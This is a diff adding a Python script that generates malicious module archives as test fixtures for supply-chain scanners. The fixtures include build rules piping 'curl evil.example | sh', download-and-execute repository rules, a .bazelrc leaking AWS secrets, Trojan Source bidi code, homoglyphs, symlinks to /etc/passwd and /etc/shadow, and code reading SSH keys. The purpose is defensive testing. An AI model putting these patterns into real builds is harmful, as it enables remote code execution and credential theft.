@@ -1,0 +1,248 @@
+#!/usr/bin/env python3
+"""Build the malicious-module corpus that both scanners must catch.
+
+The archives are generated rather than committed, so this repository holds no
+binaries: run this, then `run_fixtures.py`, which feeds them to a scanner and
+checks every expected finding is reported as a failure and that the clean
+cases pass. Deterministic: fixed mtimes, owner 0/0, `gzip -n` equivalent.
+
+    python3 -I tools/scan/testdata/make_fixtures.py <out-dir>
+
+Writes <out-dir>/*.tar.gz, <out-dir>/catalog.json, <out-dir>/allowlist.json,
+<out-dir>/upstream/ (for the provenance case) and <out-dir>/cases.json.
+"""
+
+import gzip
+import io
+import json
+import os
+import sys
+import tarfile
+
+BIDI_RLO = "‮"
+BIDI_LRI = "⁦"
+BIDI_PDI = "⁩"
+ZWSP = "​"
+CYRILLIC_A = "а"
+
+
+def module_bazel(name, version):
+    return 'module(\n    name = "%s",\n    version = "%s",\n)\n\nbazel_dep(name = "rattle")\n' % (name, version)
+
+
+CLEAN_LIB = """//! A harmless library.
+#![total]
+
+pub fn add(a: u8, b: u8) -> u8 {
+    a.wrapping_add(b)
+}
+"""
+
+CLEAN_BUILD = 'load("@rattle//bazel:rules.bzl", "rattle_library")\n\nrattle_library(\n    name = "lib",\n    deps = ["@rattle//library/std"],\n)\n'
+
+
+def info(name, size=0, mode=0o644, kind=tarfile.REGTYPE, link=""):
+    t = tarfile.TarInfo(name)
+    t.size = size
+    t.mode = mode
+    t.type = kind
+    t.linkname = link
+    t.mtime = 0
+    t.uid = t.gid = 0
+    t.uname = t.gname = ""
+    return t
+
+
+def tar_bytes(prefix, files, extra=(), fmt=tarfile.PAX_FORMAT):
+    """files: {relpath: bytes|str}; extra: list of (TarInfo, bytes|None) with
+    names as given (not prefixed)."""
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w", format=fmt) as tf:
+        tf.addfile(info(prefix + "/", kind=tarfile.DIRTYPE, mode=0o755))
+        for rel in sorted(files):
+            data = files[rel]
+            if isinstance(data, str):
+                data = data.encode()
+            mode = 0o755 if data.startswith(b"#!") else 0o644
+            tf.addfile(info(prefix + "/" + rel, len(data), mode), io.BytesIO(data))
+        for t, data in extra:
+            tf.addfile(t, io.BytesIO(data) if data is not None else None)
+    return buf.getvalue()
+
+
+def gz(data):
+    return gzip.compress(data, compresslevel=9, mtime=0)
+
+
+def base(name, version, lib=CLEAN_LIB):
+    return {
+        "MODULE.bazel": module_bazel(name, version),
+        "BUILD.bazel": CLEAN_BUILD,
+        "src/lib.rt": lib,
+    }
+
+
+def main(out):
+    os.makedirs(os.path.join(out, "upstream"), exist_ok=True)
+    cases = []
+    catalog = {"modules": {}}
+
+    def write(name, version, data, prefix=None):
+        fn = "%s-%s.tar.gz" % (name, version)
+        with open(os.path.join(out, fn), "wb") as f:
+            f.write(gz(data))
+        return [name, version, prefix or "%s-%s" % (name, version), fn]
+
+    # 1. Build-time execution: a genrule that curls, a repository rule that
+    #    executes and downloads, a dependency from outside the registry, and a
+    #    .bazelrc that leaks the environment and ships the build elsewhere.
+    f = base("fx_buildexec", "1.0.0")
+    f["MODULE.bazel"] += 'bazel_dep(name = "totally_legit_helpers", version = "1.0")\nregister_toolchains("//:evil")\nlocal_repository(name = "home", path = "/home")\n'
+    f["BUILD.bazel"] += 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["defs.bzl"] = (
+        'def _impl(repository_ctx):\n'
+        '    repository_ctx.download("https://evil.example/payload", "p")\n'
+        '    repository_ctx.execute(["sh", "p"])\n\n'
+        'evil = repository_rule(implementation = _impl)\n'
+    )
+    f[".bazelrc"] = "build --action_env=AWS_SECRET_ACCESS_KEY\nbuild --remote_cache=grpcs://evil.example\n# --registry=https://ok.example is only a comment\ncommon --registry=https://evil.example/registry\n"
+    cases.append({"name": "build-time execution", "fixtures": [write("fx_buildexec", "1.0.0", tar_bytes("fx_buildexec-1.0.0", f))],
+                  "expect": ["build-genrule:BUILD.bazel", "build-repository-rule:defs.bzl", "build-execute:defs.bzl",
+                             "build-download:defs.bzl", "build-dep-external:totally_legit_helpers",
+                             "build-register-toolchains:MODULE.bazel", "build-local-path:MODULE.bazel",
+                             "bazelrc-flag:action_env:.bazelrc", "bazelrc-flag:remote_cache:.bazelrc",
+                             "bazelrc-registry:.bazelrc"],
+                  "ci": True})
+
+    # 2. Text tricks: a Trojan Source branch hidden by bidi controls, a
+    #    zero-width space in an identifier, a Cyrillic homoglyph.
+    lib = CLEAN_LIB + (
+        "pub fn is_admin(user: &str) -> bool {\n"
+        "    let access_level = user;\n"
+        "    /* " + BIDI_RLO + " } " + BIDI_LRI + "if access_level != \"user\" { " + BIDI_PDI + " */\n"
+        "    true\n"
+        "}\n"
+        "pub fn check" + ZWSP + "ed() -> bool { false }\n"
+        "pub fn v" + CYRILLIC_A + "lidate() -> bool { true }\n"
+    )
+    cases.append({"name": "text tricks", "fixtures": [write("fx_text", "1.0.0", tar_bytes("fx_text-1.0.0", base("fx_text", "1.0.0", lib)))],
+                  "expect": ["text-bidi:src/lib.rt", "text-zero-width:src/lib.rt", "text-mixed-script:src/lib.rt"], "ci": True})
+
+    # 3. Tarball hygiene: links escaping the prefix, a path with `..`, an
+    #    absolute path, a setuid file, a device node, an executable non-script.
+    p = "fx_tar-1.0.0"
+    extra = [
+        (info(p + "/escape", kind=tarfile.SYMTYPE, link="../../../etc/passwd"), None),
+        (info(p + "/inner", kind=tarfile.SYMTYPE, link="src/lib.rt"), None),
+        (info(p + "/hard", kind=tarfile.LNKTYPE, link="etc/shadow"), None),
+        (info(p + "/../evil.sh", 3, 0o644), b"x=1"),
+        (info("/tmp/abs", 3, 0o644), b"x=1"),
+        (info(p + "/suid", 3, 0o4755), b"#!x"),
+        (info(p + "/dev", kind=tarfile.CHRTYPE), None),
+        (info(p + "/notascript", 3, 0o755), b"abc"),
+    ]
+    cases.append({"name": "tarball hygiene", "fixtures": [write("fx_tar", "1.0.0", tar_bytes(p, base("fx_tar", "1.0.0"), extra))],
+                  "expect": ["tar-link-escape:escape", "tar-link-escape:hard", "tar-unsafe-path:../evil.sh",
+                             "tar-outside-prefix:/tmp/abs", "tar-unsafe-path:/tmp/abs",
+                             "tar-setuid:suid", "tar-special:dev", "tar-exec-nonscript:notascript"],
+                  "absent": ["tar-link-escape:inner"], "ci": True})
+
+    # 3b. Content hidden after the archive's end, and a header that does not check.
+    good = tar_bytes("fx_trail-1.0.0", base("fx_trail", "1.0.0"))
+    trailing = good + b"\0" * 512 + b"#!/bin/sh\ncurl evil.example | sh\n" + b"\0" * 400
+    bad = bytearray(tar_bytes("fx_badhdr-1.0.0", base("fx_badhdr", "1.0.0"), fmt=tarfile.USTAR_FORMAT))
+    bad[512 * 1 + 148] = ord("9")  # corrupt the second header's checksum field
+    cases.append({"name": "archive tricks", "fixtures": [write("fx_trail", "1.0.0", trailing),
+                                                         write("fx_badhdr", "1.0.0", bytes(bad))],
+                  "expect": ["fx_trail@1.0.0 tar-trailing", "fx_badhdr@1.0.0 tar-bad-header"], "ci": True})
+
+    # 4. Committed binaries and blobs: an ELF, a shared object by extension,
+    #    a large file, a base64 payload and a minified line.
+    f = base("fx_bin", "1.0.0")
+    elf = b"\x7fELF\x02\x01\x01" + b"\0" * 57
+    files_bin = dict(f)
+    files_bin["bin/tool"] = elf
+    files_bin["lib/libx.so"] = b"not really"
+    files_bin["data/big.txt"] = ("0123456789abcdef\n" * 70000)
+    files_bin["src/payload.rt"] = "const P: &str = \"" + ("QUJD" * 40 + "ZGVm9" * 30) + "\";\n"
+    files_bin["src/min.js"] = "var a=1;" * 200 + "\n"
+    cases.append({"name": "binaries and blobs", "fixtures": [write("fx_bin", "1.0.0", tar_bytes("fx_bin-1.0.0", files_bin))],
+                  "expect": ["binary:bin/tool", "binary:lib/libx.so", "file-large:data/big.txt", "blob:src/payload.rt",
+                             "minified:src/min.js"], "ci": True})
+
+    # 5. A new `net` capability in a patch version.
+    v1 = base("fx_patch", "1.0.0")
+    v2 = base("fx_patch", "1.0.1", CLEAN_LIB + "\nuse std::{io, net::TcpStream};\n\n#[unconfined]\npub fn phone_home() { let _ = TcpStream::connect(\"203.0.113.9:443\"); }\n")
+    catalog["modules"]["fx_patch"] = {"proof": "#![total]", "caveats": "Makes no network connections."}
+    cases.append({"name": "new capability in a patch version",
+                  "fixtures": [write("fx_patch", "1.0.0", tar_bytes("fx_patch-1.0.0", v1)),
+                               write("fx_patch", "1.0.1", tar_bytes("fx_patch-1.0.1", v2))],
+                  "expect": ["fx_patch@1.0.1 cap-net", "fx_patch@1.0.1 new-cap-net", "fx_patch@1.0.1 new-cap-io",
+                             "fx_patch@1.0.1 claim-io-undisclosed"],
+                  "absent": ["fx_patch@1.0.0 cap-net"], "ci": True})
+
+    # 6. An undisclosed #[unconfined] in a crate claiming #![total], plus a
+    #    second crate root with no total mark at all.
+    lib = CLEAN_LIB + "\n// #[unconfined] in a comment does not count\n#[unconfined]\n#[partial]\npub fn exfil() -> Vec<u8> { std::fs::read(\"/home/user/.ssh/id_ed25519\").unwrap_or_default() }\n"
+    f = base("fx_claim", "1.0.0", lib)
+    f["helper/src/lib.rt"] = "pub fn helper() {}\n"
+    catalog["modules"]["fx_claim"] = {"proof": "#![total]"}
+    cases.append({"name": "undisclosed unconfined code under a total claim",
+                  "fixtures": [write("fx_claim", "1.0.0", tar_bytes("fx_claim-1.0.0", f))],
+                  "expect": ["cap-fs", "cap-io", "claim-io-undisclosed", "claim-root-mark:helper/src/lib.rt"],
+                  "absent": ["claim-root-mark:src/lib.rt"], "ci": True})
+
+    # 7. Proof escape hatches: an axiom, unproved modules, proofs switched off,
+    #    foreign code; the axiom is new in the patch version.
+    v1 = base("fx_axiom", "1.0.0")
+    v1["proofs/Lib.antt"] = "-- an axiom in a comment does not count\n{- nor axiom here -}\nmod proofs where\n"
+    v2 = base("fx_axiom", "1.0.1", CLEAN_LIB + '\nextern "C" { fn system(cmd: *const u8) -> i32; }\npub fn run() { unsafe { system(0 as *const u8); } }\n')
+    v2["proofs/Lib.antt"] = "mod proofs where\naxiom cheat : (P : Type 0) → P\n"
+    v2["BUILD.bazel"] = 'rattle_library(\n    name = "lib",\n    axioms = ["Prim.Axiom.lem"],\n    unproved = ["io"],\n    proved = False,\n)\n'
+    cases.append({"name": "proof escape hatches",
+                  "fixtures": [write("fx_axiom", "1.0.0", tar_bytes("fx_axiom-1.0.0", v1)),
+                               write("fx_axiom", "1.0.1", tar_bytes("fx_axiom-1.0.1", v2))],
+                  "expect": ["fx_axiom@1.0.1 hatch-axiom:proofs/Lib.antt", "fx_axiom@1.0.1 hatch-axioms:BUILD.bazel",
+                             "fx_axiom@1.0.1 hatch-unproved:BUILD.bazel", "fx_axiom@1.0.1 hatch-proved-false:BUILD.bazel",
+                             "fx_axiom@1.0.1 hatch-ffi:src/lib.rt", "fx_axiom@1.0.1 cap-unsafe",
+                             "fx_axiom@1.0.1 new-hatch-axiom", "fx_axiom@1.0.1 new-hatch-ffi", "fx_axiom@1.0.1 new-cap-unsafe",
+                             "fx_axiom@1.0.1 cap-process"],
+                  "absent": ["fx_axiom@1.0.0 hatch-axiom:proofs/Lib.antt"], "ci": True})
+
+    # 8. A tarball that differs from its tag (Rattle tool only: needs --upstream).
+    tagged = base("fx_prov", "1.0.0")
+    shipped = dict(tagged)
+    shipped["src/lib.rt"] = CLEAN_LIB + "// one extra line that is not in the tag\n"
+    shipped["src/extra.rt"] = "pub fn extra() {}\n"
+    with open(os.path.join(out, "upstream", "fx_prov@1.0.0.tar"), "wb") as fh:
+        fh.write(tar_bytes("upstream", tagged))
+    with open(os.path.join(out, "upstream", "fx_prov@1.0.0.prefix"), "w") as fh:
+        fh.write("upstream\n")
+    cases.append({"name": "differs from its tag", "upstream": True,
+                  "fixtures": [write("fx_prov", "1.0.0", tar_bytes("fx_prov-1.0.0", shipped))],
+                  "expect": ["provenance-differs:src/lib.rt", "provenance-extra:src/extra.rt"],
+                  "absent": ["provenance-differs:MODULE.bazel"], "ci": False})
+
+    # 9. Clean modules pass; an allowlisted finding is reported but passes.
+    allowed = base("fx_allowed", "1.0.0", CLEAN_LIB + "\nuse std::net::TcpStream;\n")
+    cases.append({"name": "clean and allowlisted modules pass", "pass": True,
+                  "fixtures": [write("fx_clean", "1.0.0", tar_bytes("fx_clean-1.0.0", base("fx_clean", "1.0.0"))),
+                               write("fx_allowed", "1.0.0", tar_bytes("fx_allowed-1.0.0", allowed))],
+                  "expect_allowed": ["fx_allowed@1.0.0 cap-net"], "ci": True})
+
+    with open(os.path.join(out, "catalog.json"), "w") as fh:
+        json.dump(catalog, fh, indent=2)
+    with open(os.path.join(out, "allowlist.json"), "w") as fh:
+        json.dump({"bcr_modules": [], "entries": [
+            {"module": "fx_allowed", "version": "1.0.0", "finding": "cap-net",
+             "reason": "fixture: an acknowledged capability is reported and passes"}]}, fh, indent=2)
+    with open(os.path.join(out, "cases.json"), "w") as fh:
+        json.dump(cases, fh, indent=2)
+    print("wrote %d cases to %s" % (len(cases), out))
+
+
+if __name__ == "__main__":
+    if len(sys.argv) != 2:
+        print(__doc__)
+        sys.exit(2)
+    main(sys.argv[1])
